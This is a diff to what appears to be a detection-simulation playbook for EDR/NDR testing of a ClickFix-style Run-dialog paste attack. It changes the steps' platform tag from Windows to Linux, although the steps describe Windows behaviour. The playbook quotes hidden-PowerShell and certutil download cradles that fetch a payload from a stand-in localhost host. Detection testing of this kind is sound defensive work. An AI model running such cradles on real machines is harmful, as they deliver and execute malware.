@@ -43,7 +43,7 @@ to alert is within the MTTD budget.
 
 ### 1. RunMRU paste cradle — Win+R paste seeds a download command in the Run-dialog MRU
 
-`id: step-01` · identity `www-data` · [`T1204.004`](https://attack.mitre.org/techniques/T1204/004/) · platforms `windows`
+`id: step-01` · identity `www-data` · [`T1204.004`](https://attack.mitre.org/techniques/T1204/004/) · platforms `linux`
 
 ```bash
 mkdir -p "${MARKER_DIR:-/tmp/cortexsim-edr-016}"; printf '%s\n' 'CortexSim SAFE-MODE marker SIM-EDR-016 RunMRU value: powershell -w hidden -c curl.exe http://127.0.0.1/update.bin -o %TEMP%/a.bin' > "${MARKER_DIR:-/tmp/cortexsim-edr-016}/runmru.marker"; echo cortexsim-edr-016-runmru-paste-cradle-seeded
@@ -115,7 +115,7 @@ certutil.exe -urlcache -split -f http://127.0.0.1/update.bin %TEMP%\a.bin
 
 ### 4. Correlation stitches the ABIOCs and the NGFW egress into one ClickFix incident (EDR + NDR)
 
-`id: step-04` · identity `www-data` · [`T1204.004`](https://attack.mitre.org/techniques/T1204/004/) · platforms `windows` · descends from `step-03` via `endpoint_network_stitch`
+`id: step-04` · identity `www-data` · [`T1204.004`](https://attack.mitre.org/techniques/T1204/004/) · platforms `linux` · descends from `step-03` via `endpoint_network_stitch`
 
 ```bash
 echo '[SIM-EDR-016] Stitch verification — one incident_id spanning EDR + NDR'; echo '[*] Expected: CR-EDR-0016 fuses RunMRU cradle ABIOC + explorer-parented interpreter ABIOC + LOLBin-fetch ABIOC + NGFW payload egress into one user-execution incident anchored to the explorer.exe process instance'; echo cortexsim-edr-016-cr-edr-0016-stitched-clickfix-incident
